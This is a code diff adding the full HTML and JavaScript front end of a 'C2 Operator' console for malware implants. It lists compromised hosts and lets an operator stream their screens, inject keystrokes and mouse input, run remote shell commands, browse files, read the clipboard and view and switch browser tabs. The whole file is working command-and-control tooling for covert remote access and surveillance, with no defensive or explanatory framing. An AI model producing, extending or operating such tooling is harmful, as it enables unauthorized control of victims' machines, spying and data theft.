@@ -1,0 +1,367 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>C2 Operator</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body { font-family: system-ui, sans-serif; background: #111; color: #eee; height: 100vh; display: flex; overflow: hidden; }
+    #sidebar { width: 280px; background: #1a1a1a; border-right: 1px solid #333; display: flex; flex-direction: column; }
+    #sidebar h2 { padding: 12px; border-bottom: 1px solid #333; font-size: 14px; text-transform: uppercase; color: #888; }
+    #implant-list { flex: 1; overflow-y: auto; }
+    .implant { padding: 10px 12px; border-bottom: 1px solid #222; cursor: pointer; transition: background 0.1s; }
+    .implant:hover { background: #222; }
+    .implant.active { background: #2a2a2a; border-left: 3px solid #4af; }
+    .implant .name { font-weight: 600; font-size: 13px; }
+    .implant .meta { font-size: 11px; color: #888; margin-top: 2px; }
+    .implant .status { display: inline-block; width: 8px; height: 8px; border-radius: 50%; margin-right: 6px; }
+    .implant .status.online { background: #4f4; }
+    .implant .status.offline { background: #f44; }
+    #main { flex: 1; display: flex; flex-direction: column; min-width: 0; }
+    #toolbar { padding: 8px 12px; background: #1a1a1a; border-bottom: 1px solid #333; display: flex; gap: 8px; align-items: center; flex-wrap: wrap; }
+    #toolbar button { padding: 6px 12px; background: #2a2a2a; border: 1px solid #444; color: #eee; border-radius: 4px; cursor: pointer; font-size: 12px; }
+    #toolbar button:hover { background: #333; border-color: #555; }
+    #toolbar button:disabled { opacity: 0.5; cursor: not-allowed; }
+    #toolbar select { padding: 6px 8px; background: #2a2a2a; border: 1px solid #444; color: #eee; border-radius: 4px; font-size: 12px; }
+    #toolbar input { padding: 6px 8px; background: #2a2a2a; border: 1px solid #444; color: #eee; border-radius: 4px; font-size: 12px; }
+    #canvas-wrap { flex: 1; position: relative; background: #000; overflow: hidden; }
+    #screen { display: block; position: absolute; top: 0; left: 0; image-rendering: pixelated; image-rendering: crisp-edges; }
+    #panels { display: none; flex: 1; background: #1a1a1a; border-top: 1px solid #333; }
+    #panels.active { display: flex; }
+    .panel { flex: 1; display: flex; flex-direction: column; border-left: 1px solid #333; min-width: 0; }
+    .panel:first-child { border-left: none; }
+    .panel h3 { padding: 8px 12px; border-bottom: 1px solid #333; font-size: 12px; text-transform: uppercase; color: #888; }
+    .panel-content { flex: 1; overflow: auto; padding: 8px; font-family: monospace; font-size: 12px; line-height: 1.5; }
+    #terminal { background: #0a0a0a; }
+    #terminal .prompt { color: #4f4; }
+    #terminal .stdout { color: #ddd; }
+    #terminal .stderr { color: #f88; }
+    #file-browser { white-space: pre-wrap; }
+    #clipboard { white-space: pre-wrap; }
+    #tab-list { white-space: pre-wrap; }
+    .hidden { display: none !important; }
+  </style>
+</head>
+<body>
+  <div id="sidebar">
+    <h2>Implants</h2>
+    <div id="implant-list"></div>
+  </div>
+  <div id="main">
+    <div id="toolbar">
+      <span id="current-implant" style="color:#888;font-size:12px;">No implant attached</span>
+      <button id="btn-detach" disabled>Detach</button>
+      <button id="btn-stream" disabled>Start Stream</button>
+      <button id="btn-stop-stream" disabled>Stop Stream</button>
+      <select id="monitor-select" disabled><option value="">Auto</option></select>
+      <input type="number" id="fps-input" value="10" min="1" max="30" style="width:60px" disabled title="FPS">
+      <input type="number" id="quality-input" value="80" min="10" max="100" style="width:60px" disabled title="Quality">
+      <button id="btn-shell" disabled>Shell</button>
+      <button id="btn-files" disabled>Files</button>
+      <button id="btn-clipboard" disabled>Clipboard</button>
+      <button id="btn-tabs" disabled>Tabs</button>
+    </div>
+    <div id="canvas-wrap">
+      <canvas id="screen" class="hidden"></canvas>
+    </div>
+    <div id="panels">
+      <div class="panel">
+        <h3>Terminal</h3>
+        <div id="terminal" class="panel-content"></div>
+      </div>
+      <div class="panel">
+        <h3>Files</h3>
+        <div id="file-browser" class="panel-content"></div>
+      </div>
+      <div class="panel">
+        <h3>Clipboard</h3>
+        <div id="clipboard" class="panel-content"></div>
+      </div>
+      <div class="panel">
+        <h3>Tabs</h3>
+        <div id="tab-list" class="panel-content"></div>
+      </div>
+    </div>
+  </div>
+
+<script>
+const ws = new WebSocket(`ws://${location.host}/op`);
+let currentImplant = null;
+let canvas = document.getElementById('screen');
+let ctx = canvas.getContext('2d');
+let frameCount = 0;
+let lastFrameTime = 0;
+let pendingCommands = new Map();
+let cmdId = 0;
+
+function send(event, data = {}) {
+  ws.send(JSON.stringify({ event, ...data }));
+}
+
+function sendCommand(implantId, op, args) {
+  const id = String(++cmdId);
+  return new Promise((resolve, reject) => {
+    pendingCommands.set(id, { resolve, reject, timer: setTimeout(() => {
+      pendingCommands.delete(id);
+      reject(new Error('timeout'));
+    }, 30000) });
+    ws.send(JSON.stringify({ event: 'command', implant_id: implantId, op, args, id }));
+  });
+}
+
+ws.onopen = () => console.log('Connected to C2');
+ws.onclose = () => console.log('Disconnected from C2');
+ws.onmessage = (e) => {
+  if (e.data instanceof Blob) {
+    handleBinaryFrame(e.data);
+  } else {
+    handleTextFrame(JSON.parse(e.data));
+  }
+};
+
+function handleTextFrame(msg) {
+  switch (msg.event) {
+    case 'implants_list':
+      renderImplantList(msg.implants);
+      break;
+    case 'implant_online':
+      addImplant(msg.implant_id, msg.info);
+      break;
+    case 'implant_offline':
+      removeImplant(msg.implant_id);
+      break;
+    case 'attached':
+      attachImplant(msg.implant_id, msg.info, msg.monitors);
+      break;
+    case 'detached':
+      detachImplant();
+      break;
+    default:
+      if (msg.id && pendingCommands.has(msg.id)) {
+        const { resolve, timer } = pendingCommands.get(msg.id);
+        clearTimeout(timer);
+        pendingCommands.delete(msg.id);
+        resolve(msg);
+      }
+  }
+}
+
+function handleBinaryFrame(blob) {
+  if (!currentImplant) return;
+  const img = new Image();
+  img.onload = () => {
+    canvas.width = img.width;
+    canvas.height = img.height;
+    ctx.drawImage(img, 0, 0);
+    canvas.classList.remove('hidden');
+    frameCount++;
+    const now = performance.now();
+    if (now - lastFrameTime > 1000) {
+      console.log(`FPS: ${frameCount}`);
+      frameCount = 0;
+      lastFrameTime = now;
+    }
+  };
+  img.src = URL.createObjectURL(blob);
+}
+
+function renderImplantList(implants) {
+  const list = document.getElementById('implant-list');
+  list.innerHTML = '';
+  implants.forEach(imp => addImplant(imp.id, imp.info, imp.connected_at, imp.streaming));
+}
+
+function addImplant(id, info, connectedAt, streaming) {
+  const list = document.getElementById('implant-list');
+  const div = document.createElement('div');
+  div.className = 'implant';
+  div.dataset.id = id;
+  const online = info ? 'online' : 'offline';
+  const meta = info ? `${info.os || '?'} ${info.arch || ''} • ${info.hostname || '?'}` : 'connecting...';
+  div.innerHTML = `<span class="status ${online}"></span><span class="name">${id}</span><div class="meta">${meta}</div>`;
+  div.onclick = () => send('attach', { implant_id: id });
+  list.appendChild(div);
+}
+
+function removeImplant(id) {
+  const el = document.querySelector(`.implant[data-id="${id}"]`);
+  if (el) el.remove();
+  if (currentImplant === id) detachImplant();
+}
+
+function attachImplant(id, info, monitors) {
+  currentImplant = id;
+  document.querySelectorAll('.implant').forEach(e => e.classList.toggle('active', e.dataset.id === id));
+  document.getElementById('current-implant').textContent = `Attached: ${id} — ${info.os || '?'} ${info.arch || ''} (${info.hostname || '?'})`;
+  document.getElementById('btn-detach').disabled = false;
+  document.getElementById('btn-stream').disabled = false;
+  document.getElementById('btn-stop-stream').disabled = true;
+  document.getElementById('monitor-select').disabled = false;
+  document.getElementById('fps-input').disabled = false;
+  document.getElementById('quality-input').disabled = false;
+  document.getElementById('btn-shell').disabled = false;
+  document.getElementById('btn-files').disabled = false;
+  document.getElementById('btn-clipboard').disabled = false;
+  document.getElementById('btn-tabs').disabled = false;
+  document.getElementById('panels').classList.add('active');
+
+  const select = document.getElementById('monitor-select');
+  select.innerHTML = '<option value="">Auto</option>';
+  monitors?.forEach((m, i) => {
+    const opt = document.createElement('option');
+    opt.value = i;
+    opt.textContent = `Monitor ${i}: ${m.width}x${m.height} @ ${m.scale}x`;
+    select.appendChild(opt);
+  });
+}
+
+function detachImplant() {
+  currentImplant = null;
+  document.querySelectorAll('.implant').forEach(e => e.classList.remove('active'));
+  document.getElementById('current-implant').textContent = 'No implant attached';
+  document.getElementById('btn-detach').disabled = true;
+  document.getElementById('btn-stream').disabled = true;
+  document.getElementById('btn-stop-stream').disabled = true;
+  document.getElementById('monitor-select').disabled = true;
+  document.getElementById('fps-input').disabled = true;
+  document.getElementById('quality-input').disabled = true;
+  document.getElementById('btn-shell').disabled = true;
+  document.getElementById('btn-files').disabled = true;
+  document.getElementById('btn-clipboard').disabled = true;
+  document.getElementById('btn-tabs').disabled = true;
+  document.getElementById('panels').classList.remove('active');
+  canvas.classList.add('hidden');
+  send('detach');
+}
+
+document.getElementById('btn-detach').onclick = detachImplant;
+
+document.getElementById('btn-stream').onclick = async () => {
+  const monitor = document.getElementById('monitor-select').value;
+  const fps = parseInt(document.getElementById('fps-input').value) || 10;
+  const quality = parseInt(document.getElementById('quality-input').value) || 80;
+  const args = { fps, quality };
+  if (monitor !== '') args.monitor = parseInt(monitor);
+  const res = await sendCommand(currentImplant, 'stream', args);
+  if (res.ok) {
+    document.getElementById('btn-stream').disabled = true;
+    document.getElementById('btn-stop-stream').disabled = false;
+  } else {
+    alert('Stream failed: ' + (res.error || 'unknown'));
+  }
+};
+
+document.getElementById('btn-stop-stream').onclick = async () => {
+  const res = await sendCommand(currentImplant, 'stop_stream', {});
+  if (res.ok) {
+    document.getElementById('btn-stream').disabled = false;
+    document.getElementById('btn-stop-stream').disabled = true;
+    canvas.classList.add('hidden');
+  }
+};
+
+function getCanvasCoords(e) {
+  const rect = canvas.getBoundingClientRect();
+  const scaleX = canvas.width / rect.width;
+  const scaleY = canvas.height / rect.height;
+  return {
+    x: (e.clientX - rect.left) * scaleX / canvas.width,
+    y: (e.clientY - rect.top) * scaleY / canvas.height
+  };
+}
+
+canvas.onmousemove = (e) => {
+  if (!currentImplant) return;
+  const c = getCanvasCoords(e);
+  sendCommand(currentImplant, 'mouse', { x: c.x, y: c.y });
+};
+
+canvas.onmousedown = (e) => {
+  if (!currentImplant) return;
+  const c = getCanvasCoords(e);
+  const btn = ['left', 'middle', 'right'][e.button] || 'left';
+  sendCommand(currentImplant, 'click', { x: c.x, y: c.y, button: btn, count: 1 });
+};
+
+canvas.onwheel = (e) => {
+  if (!currentImplant) return;
+  e.preventDefault();
+  const c = getCanvasCoords(e);
+  sendCommand(currentImplant, 'scroll', { x: c.x, y: c.y, dx: Math.sign(e.deltaX) * 3, dy: Math.sign(e.deltaY) * 3 });
+};
+
+document.addEventListener('keydown', (e) => {
+  if (!currentImplant || e.target.tagName === 'INPUT') return;
+  const special = ['Control','Alt','Shift','Meta','ArrowUp','ArrowDown','ArrowLeft','ArrowRight','Escape','Tab','Enter','Backspace','Delete','Home','End','PageUp','PageDown','F1','F2','F3','F4','F5','F6','F7','F8','F9','F10','F11','F12'];
+  if (special.includes(e.key)) {
+    sendCommand(currentImplant, 'special', { key: e.key, down: true });
+  } else if (e.key.length === 1) {
+    sendCommand(currentImplant, 'key', { key: e.key, down: true });
+  }
+});
+
+document.addEventListener('keyup', (e) => {
+  if (!currentImplant || e.target.tagName === 'INPUT') return;
+  const special = ['Control','Alt','Shift','Meta','ArrowUp','ArrowDown','ArrowLeft','ArrowRight','Escape','Tab','Enter','Backspace','Delete','Home','End','PageUp','PageDown','F1','F2','F3','F4','F5','F6','F7','F8','F9','F10','F11','F12'];
+  if (special.includes(e.key)) {
+    sendCommand(currentImplant, 'special', { key: e.key, down: false });
+  } else if (e.key.length === 1) {
+    sendCommand(currentImplant, 'key', { key: e.key, down: false });
+  }
+});
+
+document.getElementById('btn-shell').onclick = async () => {
+  const cmd = prompt('Command:');
+  if (!cmd) return;
+  const res = await sendCommand(currentImplant, 'shell', { cmd });
+  appendTerminal(`$ ${cmd}\n`, 'prompt');
+  if (res.stdout) appendTerminal(res.stdout, 'stdout');
+  if (res.stderr) appendTerminal(res.stderr, 'stderr');
+  appendTerminal(`[exit ${res.exit_code}]\n`, 'stderr');
+};
+
+function appendTerminal(text, cls) {
+  const term = document.getElementById('terminal');
+  const div = document.createElement('div');
+  div.className = cls;
+  div.textContent = text;
+  term.appendChild(div);
+  term.scrollTop = term.scrollHeight;
+}
+
+document.getElementById('btn-files').onclick = async () => {
+  const path = prompt('Path (empty for cwd):', '');
+  const res = await sendCommand(currentImplant, 'ls', { path: path || undefined });
+  const fb = document.getElementById('file-browser');
+  fb.textContent = '';
+  if (!res.ok) { fb.textContent = 'Error: ' + (res.error || 'unknown'); return; }
+  res.entries.forEach(e => {
+    const line = document.createElement('div');
+    line.textContent = `${e.type === 'dir' ? '📁' : '📄'} ${e.name} (${e.size} bytes)`;
+    fb.appendChild(line);
+  });
+};
+
+document.getElementById('btn-clipboard').onclick = async () => {
+  const res = await sendCommand(currentImplant, 'clip_get', {});
+  document.getElementById('clipboard').textContent = res.ok ? res.text : 'Error: ' + (res.error || 'unknown');
+};
+
+document.getElementById('btn-tabs').onclick = async () => {
+  const res = await sendCommand(currentImplant, 'tabs', {});
+  const tl = document.getElementById('tab-list');
+  tl.textContent = '';
+  if (!res.ok) { tl.textContent = 'Error: ' + (res.error || 'unknown'); return; }
+  res.tabs.forEach(t => {
+    const line = document.createElement('div');
+    line.textContent = `${t.active ? '▶' : ' '} [${t.id}] ${t.title} — ${t.url}`;
+    line.onclick = () => sendCommand(currentImplant, 'focus', { tab_id: t.id });
+    line.style.cursor = 'pointer';
+    tl.appendChild(line);
+  });
+};
+
+canvas.style.cursor = 'crosshair';
+</script>
+</body>
+</html>
